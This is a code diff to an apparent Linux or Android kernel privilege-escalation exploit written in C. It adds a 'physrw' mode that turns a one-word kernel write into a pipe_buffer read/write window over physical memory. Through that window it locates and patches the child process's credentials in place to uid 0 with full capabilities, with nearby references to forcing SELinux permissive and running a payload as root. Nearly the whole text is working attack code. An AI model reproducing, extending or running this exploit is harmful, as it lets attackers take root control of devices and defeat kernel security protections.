@@ -224,9 +224,13 @@ static unsigned long long g_init_ucounts_rt, g_init_groups_rt, g_init_cred_rt;
 static int g_rel_mode;
 static unsigned long long g_slide;
 static unsigned long long g_rel_abs;
+/* mode 3 (word write): the literal 8-byte value rb_erase stores at the
+ * target. Only the pipe-physrw path uses this. */
+static unsigned long long g_rel_word;
 static int g_held;
 static int g_fake_stage;
 static int g_exec_payload; /* ksu mode: run PAYLOAD_CMD as the fake-cred root */
+static int g_physrw;        /* physrw mode: pipe window instead of a fake cred */
 static int g_cred_sig_adopted; /* discovery replaced the table's cred_req */
 static int g_full_shell;
 static int g_root_ok;
@@ -2190,6 +2194,13 @@ static void run_plant(unsigned long long target, int tag, int mode,
             logf("[+] plant%d fake cred off=%#zx blob=%#zx sec=%#llx\n",
                  tag, off, blob, page + blob);
         }
+        else if (mode == 3)
+        {
+            /* pipe-physrw word write: store g_rel_word at target.  The
+             * payload page carries the same fake-parent/target pair; only
+             * the stored word differs from the zero mode. */
+            build_payload(payload, off, g_rel_word, target);
+        }
         else
         {
             build_payload(payload, off, 0, target);
@@ -2504,6 +2515,393 @@ static unsigned long long leak_cred(unsigned char *raw,
         close(st[0]);
         kill(p, SIGKILL);
         waitpid(p, NULL, 0);
+    }
+    return 0;
+}
+
+/* ---- pipe-physrw window (utilization path: pipe_buffer page re-point) ----
+ *
+ * The 98260 write primitive stores one 8-byte word per plant (the rb_erase
+ * relink).  Re-pointing a pipe's own first buffer at an arbitrary struct
+ * page turns a series of one-shot word writes into a userspace read/write
+ * window over physical memory: pipe_read copies out of the pointed page and
+ * a merged pipe_write (PIPE_BUF_FLAG_CAN_MERGE) appends into it.  The
+ * window needs three runtime facts, and the trace machinery already leaks
+ * all of them:
+ *
+ *   pipe_buffer[0] VA -- the kcalloc(bytes_req 0x280) record for this pid,
+ *                        written the moment pipe(2) ran
+ *   the fill page pfn -- the order-0 page_alloc record for this pid while
+ *                        the 4095 magic bytes were staged into the pipe
+ *   the linear base   -- g_base (calibrate_base + the per-plant vote)
+ *
+ * vmemmap is a build constant here: every image this chain targets links at
+ * 0xffffffc008000000 (39-bit VA), so
+ * VMEMMAP_START = -(1 << (39 - 12 - 1 + 6)) = 0xfffffffc00000000.
+ * The magic-byte readback proves the whole chain (bufs VA + pfn + vmemmap
+ * + base) before anything is written through the window.
+ *
+ * Buffer lifetime rules the window must respect:
+ *   - never fully drain the buffer (len == 0 releases it, and the release
+ *     would put_page() the re-pointed target page), so reads stage
+ *     len = 4096 and consume 4095;
+ *   - a merged write appends at buf->offset + buf->len and needs
+ *     offset + len + chars <= PAGE_SIZE, and chars == 0 when the chunk is
+ *     exactly PAGE_SIZE, so write chunks stay <= 4095 and the last byte of
+ *     a page gets its own 1-byte chunk;
+ *   - the fill page keeps its pipe reference even while bufs[0].page is
+ *     re-pointed, so restoring the original pointer before close keeps
+ *     the refcount balanced. */
+#define PHYSRW_VMEMMAP 0xFFFFFFFC00000000ULL
+#define PHYSRW_FILL    4095
+
+struct phys_window
+{
+    int rfd, wfd;
+    unsigned long long bufs;      /* kernel VA of pipe_buffer[0] */
+    unsigned long long fill_page; /* struct page * of the magic page */
+    unsigned char magic[PHYSRW_FILL];
+    unsigned char page[4096];
+    unsigned long long vmemmap;
+};
+
+static unsigned char physrw_magic_at(size_t i)
+{
+    return (unsigned char)(i * 7 + 13);
+}
+
+/* One mode-3 plant: rb_erase stores `word` at `target`. */
+static int physrw_word(unsigned long long target, unsigned long long word,
+                       const char *what, unsigned char *raw)
+{
+    g_rel_word = word;
+    return stage_write_retry(target, 3, what, raw, 3, NULL);
+}
+
+/* Point pipe_buffer[0]: page pointer, then {offset,len} state. */
+static int physrw_point(struct phys_window *w, unsigned long long page_struct,
+                        unsigned offset, unsigned len, unsigned char *raw)
+{
+    if (physrw_word(w->bufs, page_struct, "win_page", raw))
+        return -1;
+    return physrw_word(w->bufs + 8,
+                       (unsigned long long)offset |
+                           ((unsigned long long)len << 32),
+                       "win_state", raw);
+}
+
+/* Read [0,4095) of the pointed page: len stages as 4096 so the 4095-byte
+ * read leaves one byte in the buffer (a drained buffer is released). */
+static int physrw_read_page(struct phys_window *w,
+                            unsigned long long page_struct, unsigned char *raw)
+{
+    if (physrw_point(w, page_struct, 0, 4096, raw))
+        return -1;
+    return read(w->rfd, w->page, 4095) == 4095 ? 0 : -1;
+}
+
+/* Append len bytes at the pointed page's offset off.  off + len must stay
+ * inside one page and len <= 4095 (a PAGE_SIZE chunk has chars == 0 and
+ * would allocate a fresh buffer instead of merging). */
+static int physrw_write_at(struct phys_window *w,
+                           unsigned long long page_struct, unsigned off,
+                           const unsigned char *data, unsigned len,
+                           unsigned char *raw)
+{
+    if (physrw_point(w, page_struct, off, 0, raw))
+        return -1;
+    while (len)
+    {
+        ssize_t r = write(w->wfd, data, len);
+
+        if (r <= 0)
+            return -1;
+        data += r;
+        len -= (unsigned)r;
+    }
+    return 0;
+}
+
+/* Read a linear-map VA range through the window, one page per re-point. */
+static int physrw_read_va(struct phys_window *w, unsigned long long va,
+                          unsigned char *out, unsigned len, unsigned char *raw)
+{
+    while (len)
+    {
+        unsigned long long pa = va - g_base;
+        unsigned long long page_struct = w->vmemmap + ((pa >> 12) << 6);
+        unsigned in_page = (unsigned)(pa & 0xfff);
+        unsigned chunk = 4096 - in_page;
+
+        if (chunk > len)
+            chunk = len;
+        if (physrw_read_page(w, page_struct, raw))
+            return -1;
+        memcpy(out, w->page + in_page, chunk);
+        out += chunk;
+        va += chunk;
+        len -= chunk;
+    }
+    return 0;
+}
+
+/* Patch a linear-map VA range through the window (merged appends, one
+ * re-point per page; the last byte of a page is its own 1-byte chunk). */
+static int physrw_write_va(struct phys_window *w, unsigned long long va,
+                           const unsigned char *data, unsigned len,
+                           unsigned char *raw)
+{
+    while (len)
+    {
+        unsigned long long pa = va - g_base;
+        unsigned long long page_struct = w->vmemmap + ((pa >> 12) << 6);
+        unsigned in_page = (unsigned)(pa & 0xfff);
+        unsigned chunk = 4096 - in_page;
+
+        if (chunk > 4095)
+            chunk = 4095;
+        if (chunk > len)
+            chunk = len;
+        if (physrw_write_at(w, page_struct, in_page, data, chunk, raw))
+            return -1;
+        data += chunk;
+        va += chunk;
+        len -= chunk;
+    }
+    return 0;
+}
+
+/* kmem_cache_alloc records for this pid with bytes_req == want. */
+static int physrw_scan_exact(const unsigned char *b, size_t n, int pid,
+                             unsigned long long want,
+                             unsigned long long *out)
+{
+    int cnt = 0;
+
+    for (size_t i = 8; i + 32 <= n; i += 4)
+    {
+        if (u32(b, i - 4) != (unsigned)pid)
+            continue;
+        if (u64(b, i + 16) != want || !is_kernel_ptr(u64(b, i + 8)))
+            continue;
+        if (!cnt)
+            *out = u64(b, i + 8);
+        cnt++;
+    }
+    return cnt;
+}
+
+/* order-0 page_alloc records for this pid (the magic fill page is one of
+ * them; newest first -- the fill write is the last alloc in the window). */
+static int physrw_scan_pfns(const unsigned char *b, size_t n, int pid,
+                            unsigned long long *out, int max)
+{
+    unsigned long long tmp[64];
+    int cnt = 0;
+
+    for (size_t i = 16; i + 12 <= n && cnt < 64; i += 4)
+    {
+        unsigned long long pfn = u64(b, i);
+
+        if (pfn >= (1ULL << 26) || (int)u32(b, i + 8) != 0 ||
+            u32(b, i - 4) != (unsigned)pid ||
+            (u32(b, i - 8) & 0xffff) != g_t_page_alloc)
+            continue;
+        {
+            int dup = 0;
+
+            for (int j = 0; j < cnt; j++)
+                if (tmp[j] == pfn)
+                    dup = 1;
+            if (!dup)
+                tmp[cnt++] = pfn;
+        }
+    }
+    {
+        int take = cnt < max ? cnt : max;
+
+        for (int j = 0; j < take; j++)
+            out[j] = tmp[take - 1 - j];
+    }
+    return cnt < max ? cnt : max;
+}
+
+/*
+ * pipe-physrw endgame: stage the window, identify the fill page by its
+ * magic bytes, read and validate the child's real cred, patch it in place
+ * (zeros over uid..securebits, full caps), restore the buffer's page, then
+ * verify through the poke protocol.  Returns 0 once the child answers
+ * uid 0; -1 on any failure (the caller parks -- a half-written cred must
+ * not be retried blindly).
+ *
+ * Differences from the fake-cred path: no forged cred object, no
+ * task->cred pointer swap, no refcounted sub-objects to fake -- the real
+ * cred keeps its user_ns/ucounts/group_info/security pointers, so there is
+ * nothing to leak or double-free and the child can exit normally.
+ */
+static int run_physrw_endgame(unsigned long long cred_va, int go_fd,
+                              int st_fd, unsigned char *raw)
+{
+    struct phys_window w;
+    unsigned long long pfns[16];
+    unsigned char cred[256];
+    unsigned self_uid = (unsigned)getuid();
+    unsigned span;
+    int npfn, i, found = 0, pfd[2];
+    long n;
+
+    memset(&w, 0, sizeof(w));
+    w.vmemmap = PHYSRW_VMEMMAP;
+    memset(cred, 0, sizeof(cred));
+    for (i = 0; i < PHYSRW_FILL; i++)
+        w.magic[i] = physrw_magic_at((size_t)i);
+
+    if (G_CAP_AMB + 8 <= G_CRED_UID_OFF ||
+        G_CAP_AMB + 8 - G_CRED_UID_OFF > sizeof(cred) ||
+        G_CAP_INH < G_CRED_UID_OFF)
+    {
+        logf("[-] physrw: implausible cred geometry (uid=%#llx inh=%#llx "
+             "amb=%#llx)\n", (unsigned long long)G_CRED_UID_OFF,
+             (unsigned long long)G_CAP_INH,
+             (unsigned long long)G_CAP_AMB);
+        return -1;
+    }
+    span = (unsigned)(G_CAP_AMB + 8 - G_CRED_UID_OFF);
+
+    /* Stage the pipe while the trace runs, so both the pipe_buffer array
+     * (kcalloc 16 * 40 = 0x280) and the fill page (order-0 alloc) are
+     * recorded on the traced cpu. */
+    pin(g_cpu);
+    if (pipe(pfd))
+    {
+        logf("[-] physrw: pipe failed errno=%d\n", errno);
+        return -1;
+    }
+    w.rfd = pfd[0];
+    w.wfd = pfd[1];
+    trace_start();
+    if (write(w.wfd, w.magic, PHYSRW_FILL) != PHYSRW_FILL)
+    {
+        logf("[-] physrw: fill write failed errno=%d\n", errno);
+        trace_stop();
+        return -1;
+    }
+    trace_stop();
+
+    n = read_cpu(g_cpu, raw, 48u << 20);
+    if (n <= 0)
+    {
+        logf("[-] physrw: trace read failed\n");
+        return -1;
+    }
+    {
+        int cnt = physrw_scan_exact(raw, (size_t)n, getpid(), 640, &w.bufs);
+        const unsigned long long ring_sizes[] = {320, 1280, 2560};
+
+        if (cnt != 1)
+        {
+            for (size_t ri = 0; ri < sizeof(ring_sizes) /
+                                        sizeof(ring_sizes[0]) && cnt != 1; ri++)
+            {
+                cnt = physrw_scan_exact(raw, (size_t)n, getpid(),
+                                         ring_sizes[ri], &w.bufs);
+                if (cnt == 1)
+                    logf("[!] physrw: non-default ring size %llu\n",
+                         ring_sizes[ri]);
+            }
+        }
+        if (cnt != 1)
+        {
+            logf("[-] physrw: pipe_buffer alloc not unique (%d records for "
+                 "this pid); refusing to aim blind writes\n", cnt);
+            return -1;
+        }
+    }
+    npfn = physrw_scan_pfns(raw, (size_t)n, getpid(), pfns, 16);
+    logf("[+] physrw: pipe_buffer=%#llx vmemmap=%#llx base=%#llx "
+         "pfn_candidates=%d\n",
+         w.bufs, w.vmemmap, g_base, npfn);
+    if (!npfn || !g_base)
+    {
+        logf("[-] physrw: no fill-page candidates or no linear base\n");
+        return -1;
+    }
+
+    /* Identify the fill page.  Every candidate is a page this pid
+     * allocated, so a wrong guess only reads the wrong (valid) page --
+     * the magic compare is a safe oracle for the whole window chain. */
+    for (i = 0; i < npfn && !found; i++)
+    {
+        unsigned long long page_struct = w.vmemmap + (pfns[i] << 6);
+
+        if (physrw_read_page(&w, page_struct, raw))
+            return -1;
+        if (!memcmp(w.page, w.magic, 4095))
+        {
+            w.fill_page = page_struct;
+            found = 1;
+        }
+    }
+    if (!found)
+    {
+        logf("[-] physrw: fill page not identified (magic mismatch on all "
+             "candidates; vmemmap or ring signature wrong)\n");
+        return -1;
+    }
+    logf("[+] physrw: fill page identified; window verified\n");
+
+    /* Read the child's cred and validate every uid word before writing. */
+    if (physrw_read_va(&w, cred_va + G_CRED_UID_OFF, cred, span, raw))
+    {
+        logf("[-] physrw: cred read through the window failed\n");
+        return -1;
+    }
+    for (i = 0; i < 8; i++)
+    {
+        if (*(unsigned *)(cred + 4 * i) != self_uid)
+        {
+            logf("[-] physrw: cred word %d = %#x (want %u); wrong page or "
+                 "wrong geometry, refusing to write\n",
+                 i, *(unsigned *)(cred + 4 * i), self_uid);
+            return -1;
+        }
+    }
+    logf("[+] physrw: cred at %#llx validated (uid block = %u x8)\n",
+         cred_va, self_uid);
+
+    /* In-place patch: zeros over uid..fsgid+securebits, full caps. */
+    memset(cred, 0, span);
+    *(unsigned long long *)(cred + G_CAP_INH - G_CRED_UID_OFF) = G_FULLCAP;
+    *(unsigned long long *)(cred + G_CAP_PERM - G_CRED_UID_OFF) = G_FULLCAP;
+    *(unsigned long long *)(cred + G_CAP_EFF - G_CRED_UID_OFF) = G_FULLCAP;
+    *(unsigned long long *)(cred + G_CAP_BSET - G_CRED_UID_OFF) = G_FULLCAP;
+    *(unsigned long long *)(cred + G_CAP_AMB - G_CRED_UID_OFF) = G_FULLCAP;
+    if (physrw_write_va(&w, cred_va + G_CRED_UID_OFF, cred, span, raw))
+    {
+        logf("[-] physrw: cred write through the window failed\n");
+        return -1;
+    }
+    logf("[+] physrw: cred patched in place (zeros + %llx caps)\n",
+         (unsigned long long)G_FULLCAP);
+
+    /* Restore the fill page pointer so closing the pipe puts the page the
+     * buffer actually owns (the cred page is a slab page whose refcount
+     * was never taken). */
+    if (physrw_word(w.bufs, w.fill_page, "win_restore", raw))
+        return -1;
+    close(w.wfd);
+    close(w.rfd);
+
+    {
+        int cuid = -1, ceuid = -1;
+
+        if (poke_child(go_fd, st_fd, 'P', &cuid, &ceuid) != 0 || cuid != 0)
+        {
+            logf("[-] physrw: cred patch not visible (uid=%d euid=%d)\n",
+                 cuid, ceuid);
+            return -1;
+        }
+        logf("[+] physrw: child uid=0 through the in-place cred patch\n");
     }
     return 0;
 }
@@ -3394,6 +3792,18 @@ int main(int argc, char **argv)
         g_exec_payload = 1;
         (void)setenv("IC_EXEC_PAYLOAD", "1", 1);
     }
+    if (argc > 1 && !strcmp(argv[1], "physrw"))
+    {
+        /* Same endgame and handoff as ksu, but the credential switch goes
+         * through a pipe_buffer physical-read/write window: the child's
+         * real cred is patched in place instead of pointed at a forged
+         * one.  Everything before the cred stage (discovery, SELinux
+         * permissive, vr de-tag) is identical. */
+        g_fake_stage = 1;
+        g_exec_payload = 1;
+        g_physrw = 1;
+        (void)setenv("IC_EXEC_PAYLOAD", "1", 1);
+    }
     if (argc > 1 && !strcmp(argv[1], "sites")) {
         setvbuf(stdout, NULL, _IONBF, 0);
         pin(g_cpu);
@@ -3845,7 +4255,7 @@ int main(int argc, char **argv)
             waitpid(C, NULL, 0);
             return 1;
         }
-        if (!g_child_task)
+        if (!g_physrw && !g_child_task)
             park_forever("child task not leaked");
 
         /* SELinux must be Permissive before the child runs anything, and this
@@ -3955,6 +4365,20 @@ int main(int argc, char **argv)
         if (defeat_vr(g_child_task, raw))
             park_forever("vr de-tag failed");
         tmark("vr");
+        if (g_physrw)
+        {
+            /* Utilization-path variant: swap the fake-cred plant for the
+             * pipe physical-read/write window.  The child's REAL cred is
+             * patched in place (no forged object, no task->cred pointer
+             * swap); the window is validated against the staged magic
+             * page and the cred's own uid block before anything is
+             * written. */
+            if (run_physrw_endgame(R, go_fd, st_fd, raw))
+                park_forever("pipe-physrw endgame failed");
+            tmark("physrw");
+        }
+        else
+        {
         memset(&fc, 0, sizeof(fc));
 /*
  * The self-parent erase takes the RB_EMPTY_NODE WARN; this profile's
@@ -4085,6 +4509,7 @@ int main(int argc, char **argv)
                 if (a == 7)
                     park_forever("fake euid fix failed");
             }
+        }
         }
     }
     tmark("fake_uids");
